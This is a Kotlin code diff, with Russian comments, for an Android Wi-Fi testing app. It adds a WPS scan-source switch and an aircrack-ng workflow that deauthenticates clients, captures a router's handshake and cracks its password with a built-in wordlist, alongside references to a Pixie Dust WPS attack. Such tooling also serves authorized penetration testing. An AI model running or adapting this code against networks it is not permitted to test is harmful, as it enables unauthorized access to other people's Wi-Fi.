@@ -25,6 +25,7 @@ import com.example.wps.PixieAttackResult
 import com.example.wps.WpsAccessPoint
 import com.example.wps.WpsAttackManager
 import com.example.wps.WpsToolSet
+import com.example.wps.toWpsAccessPoint
 import java.io.File
 import java.text.SimpleDateFormat
 import java.util.Date
@@ -107,10 +108,20 @@ data class CommandLogEntry(
   val stepLabel: String? = null,
 )
 
+/** Источник списка сетей для WPS: системный скан Android или wash в monitor mode. */
+enum class WpsScanSource(val label: String) {
+  ANDROID("Android-скан"),
+  MONITOR("Monitor wash"),
+}
+
 data class WpsUiState(
   val isScanning: Boolean = false,
   val isAttacking: Boolean = false,
+  val scanSource: WpsScanSource = WpsScanSource.ANDROID,
+  /** Текущий список для показа (из выбранного источника). */
   val accessPoints: List<WpsAccessPoint> = emptyList(),
+  val androidAccessPoints: List<WpsAccessPoint> = emptyList(),
+  val monitorAccessPoints: List<WpsAccessPoint> = emptyList(),
   val selectedBssid: String? = null,
   val tools: WpsToolSet = WpsToolSet(),
   val status: String? = null,
@@ -349,18 +360,32 @@ class MonitorTesterViewModel(
         )
       }
       try {
-        // 1. Системный скан Android: даёт MAC роутера и верную защиту
-        // даже без monitor mode и без wash.
-        val systemNetworks = runSystemWifiScan()
-        if (systemNetworks.isNotEmpty()) {
-          monitorScanner.mergeSystemScan(systemNetworks)
-          appendWpsLog(listOf("Системный скан Android: ${systemNetworks.size} сетей"))
+        val source = _uiState.value.wps.scanSource
+        if (source == WpsScanSource.ANDROID) {
+          val networks = runSystemWifiScan()
+          if (networks.isNotEmpty()) monitorScanner.mergeSystemScan(networks)
+          val points = networks.map { it.toWpsAccessPoint() }
+          _uiState.update { state ->
+            state.copy(
+              wps = state.wps.copy(
+                isScanning = false,
+                androidAccessPoints = points,
+                accessPoints = points,
+                selectedBssid = state.wps.selectedBssid
+                  ?.takeIf { bssid -> points.any { it.bssid == bssid } },
+                status = if (points.isEmpty()) {
+                  "Android-скан пуст: включите Wi-Fi и нажмите снова."
+                } else {
+                  "Android-скан: ${points.size} сетей · MAC и защита из WiFi-сервиса"
+                },
+              ),
+            )
+          }
+          return@launch
         }
-        val systemPoints = systemNetworks.map { it.toWpsAccessPoint() }
 
-        // 2. wash в monitor mode — уточняет WPS-версию и блокировку.
         val target = ensureMonitorForWps("WPS-скан")
-        val washPoints = if (target == null) {
+        val points = if (target == null) {
           emptyList()
         } else {
           monitorScanner.stop(logger)
@@ -375,22 +400,19 @@ class MonitorTesterViewModel(
             ).also { appendWpsLog(listOf(it.message)) }.accessPoints
           }
         }
-
-        val merged = mergeWpsSources(washPoints, systemPoints)
-        val message = when {
-          merged.isEmpty() -> "Сети не найдены. Проверьте, что Wi-Fi включён, и нажмите «Сканировать WPS» ещё раз."
-          target == null -> "Monitor Mode не включён. Показаны сети из системного скана Android (${merged.size}). Атака Pixie Dust требует monitor mode."
-          washPoints.isEmpty() -> "wash не дал WPS-точек. Показаны сети из системного скана Android (${merged.size})."
-          else -> "Найдено WPS-точек: ${washPoints.size}${if (merged.size > washPoints.size) " · всего сетей: ${merged.size}" else ""}"
-        }
         _uiState.update { state ->
           state.copy(
             wps = state.wps.copy(
               isScanning = false,
-              accessPoints = merged,
+              monitorAccessPoints = points,
+              accessPoints = points,
               selectedBssid = state.wps.selectedBssid
-                ?.takeIf { bssid -> merged.any { it.bssid == bssid } },
-              status = message,
+                ?.takeIf { bssid -> points.any { it.bssid == bssid } },
+              status = when {
+                target == null -> "Monitor Mode не включён: ${state.wps.status ?: "нет причины"}"
+                points.isEmpty() -> "wash не нашёл WPS-точек на этом канале и драйвере."
+                else -> "Monitor wash: ${points.size} WPS-точек"
+              },
             ),
           )
         }
@@ -415,42 +437,140 @@ class MonitorTesterViewModel(
     WifiHardwareParser.parseCmdWifiScanResults(result.stdout)
   }
 
-  private fun ScannedWifiNetwork.toWpsAccessPoint(): WpsAccessPoint = WpsAccessPoint(
-    bssid = bssid,
-    ssid = if (isHiddenSsid) "" else ssid,
-    channel = channel,
-    rssiDbm = rssiDbm,
-    wpsVersion = if (hasWps) "WPS" else "?",
-    locked = false,
-    vendor = "",
-    securityLabel = encryption.label,
-    fromSystemScan = true,
-  )
+  fun setWpsScanSource(source: WpsScanSource) {
+    _uiState.update { state ->
+      val next = when (source) {
+        WpsScanSource.ANDROID -> state.wps.androidAccessPoints
+        WpsScanSource.MONITOR -> state.wps.monitorAccessPoints
+      }
+      state.copy(
+        wps = state.wps.copy(
+          scanSource = source,
+          accessPoints = next,
+          selectedBssid = state.wps.selectedBssid?.takeIf { bssid -> next.any { it.bssid == bssid } },
+          status = if (next.isEmpty()) {
+            "Источник: ${source.label}. Нажмите «Сканировать WPS»."
+          } else {
+            "${source.label}: ${next.size} сетей"
+          },
+        ),
+      )
+    }
+  }
 
-  private fun mergeWpsSources(
-    washPoints: List<WpsAccessPoint>,
-    systemPoints: List<WpsAccessPoint>,
-  ): List<WpsAccessPoint> {
-    val byBssid = LinkedHashMap<String, WpsAccessPoint>()
-    washPoints.forEach { byBssid[it.bssid] = it }
-    systemPoints.forEach { point ->
-      val existing = byBssid[point.bssid]
-      byBssid[point.bssid] = if (existing == null) {
-        point
-      } else {
-        existing.copy(
-          ssid = existing.ssid.ifBlank { point.ssid },
-          channel = existing.channel ?: point.channel,
-          rssiDbm = existing.rssiDbm ?: point.rssiDbm,
-          securityLabel = existing.securityLabel.ifBlank { point.securityLabel },
+  /** Выбор сети из главного сканера: точка попадает в список WPS и сразу выделяется. */
+  fun prepareWpsFromNetwork(network: ScannedWifiNetwork) {
+    val point = network.toWpsAccessPoint()
+    _uiState.update { state ->
+      val android = (state.wps.androidAccessPoints.filterNot { it.bssid == point.bssid } + point)
+        .sortedByDescending { it.rssiDbm ?: Int.MIN_VALUE }
+      state.copy(
+        wps = state.wps.copy(
+          scanSource = WpsScanSource.ANDROID,
+          androidAccessPoints = android,
+          accessPoints = android,
+          selectedBssid = point.bssid,
+          status = "Выбрана сеть ${point.displayName} (${point.bssid}). Выберите действие в панели WPS.",
+        ),
+      )
+    }
+  }
+
+  /** aircrack-ng по выбранной сети: захват рукопожатия tcpdump + деаут, затем словарь. */
+  fun startNetworkCrack() {
+    val snapshot = _uiState.value
+    if (snapshot.wps.isAttacking || snapshot.wps.isCracking || snapshot.wps.isScanning) return
+    if (modeController.isSwitchInProgress || snapshot.isRunningDiagnostics) return
+    val ap = snapshot.wps.selectedAccessPoint
+    if (ap == null) {
+      appendWpsLog(listOf("Выберите сеть для aircrack-ng."))
+      return
+    }
+    crackJob?.cancel()
+    crackJob = viewModelScope.launch {
+      val job = coroutineContext[Job]
+      _uiState.update {
+        it.copy(
+          wps = it.wps.copy(
+            isCracking = true,
+            crackResult = null,
+            crackLog = emptyList(),
+            status = "aircrack-ng: захват рукопожатия ${ap.displayName}…",
+          ),
         )
       }
+      try {
+        val wordlist = ensureWordlistPath()
+        if (wordlist == null) {
+          appendWpsCrackLog(listOf("Словарь недоступен: не удалось подготовить common.txt"))
+          return@launch
+        }
+        val target = ensureMonitorForWps("aircrack-ng") ?: return@launch
+        monitorScanner.stop(logger)
+        val iface = target.first.interfaceName
+        if (iface.isNullOrBlank()) return@launch
+        val capture = wpsManager.captureHandshake(
+          scope = this,
+          iface = iface,
+          bssid = ap.bssid,
+          channel = ap.channel,
+          logger = logger,
+          onLine = { line -> appendWpsCrackLog(listOf(line)) },
+        )
+        if (capture == null) {
+          val fail = AircrackResult(
+            success = false,
+            key = null,
+            message = "Рукопожатие не захвачено. Подойдите ближе к роутеру и повторите.",
+            rawOutput = "",
+            elapsedMs = 0L,
+          )
+          _uiState.update { it.copy(wps = it.wps.copy(crackResult = fail, status = fail.message)) }
+          return@launch
+        }
+        _uiState.update { it.copy(wps = it.wps.copy(status = "aircrack-ng: подбор пароля по словарю…")) }
+        val result = aircrackCracker.crack(
+          capturePath = capture,
+          wordlistPath = wordlist,
+          bssid = ap.bssid,
+          essid = ap.ssid.takeIf { it.isNotBlank() },
+          timeoutSeconds = 600,
+          logger = logger,
+          onLine = { line -> appendWpsCrackLog(listOf(line)) },
+          isCancelled = { job?.isActive != true },
+        )
+        _uiState.update { it.copy(wps = it.wps.copy(crackResult = result, status = result.message)) }
+      } catch (ce: CancellationException) {
+        throw ce
+      } catch (e: Exception) {
+        appendWpsCrackLog(listOf("Ошибка aircrack-ng: ${e.message ?: e::class.java.simpleName}"))
+        _uiState.update { it.copy(wps = it.wps.copy(status = "Ошибка aircrack-ng")) }
+      } finally {
+        _uiState.update { it.copy(wps = it.wps.copy(isCracking = false)) }
+      }
     }
-    return byBssid.values.sortedWith(
-      compareByDescending<WpsAccessPoint> { it.wpsVersion == "WPS" }
-        .thenByDescending { !it.fromSystemScan }
-        .thenByDescending { it.rssiDbm ?: Int.MIN_VALUE },
-    )
+  }
+
+  /** Путь к словарю: выбранный пользователем или встроенный common.txt. */
+  private suspend fun ensureWordlistPath(): String? {
+    _uiState.value.wps.wordlistPath?.let { if (File(it).isFile) return it }
+    val ctx = appContext ?: return null
+    val dest = withContext(Dispatchers.IO) {
+      runCatching {
+        val dir = File(ctx.filesDir, "wordlists").apply { mkdirs() }
+        val file = File(dir, "common.txt")
+        if (!file.isFile || file.length() == 0L) {
+          ctx.assets.open("wordlists/common.txt").use { input ->
+            file.outputStream().use { output -> input.copyTo(output) }
+          }
+        }
+        file
+      }.getOrNull()
+    } ?: return null
+    _uiState.update {
+      it.copy(wps = it.wps.copy(wordlistPath = dest.absolutePath, wordlistLabel = "common.txt (встроенный)"))
+    }
+    return dest.absolutePath
   }
 
   fun startPixieDustAttack(
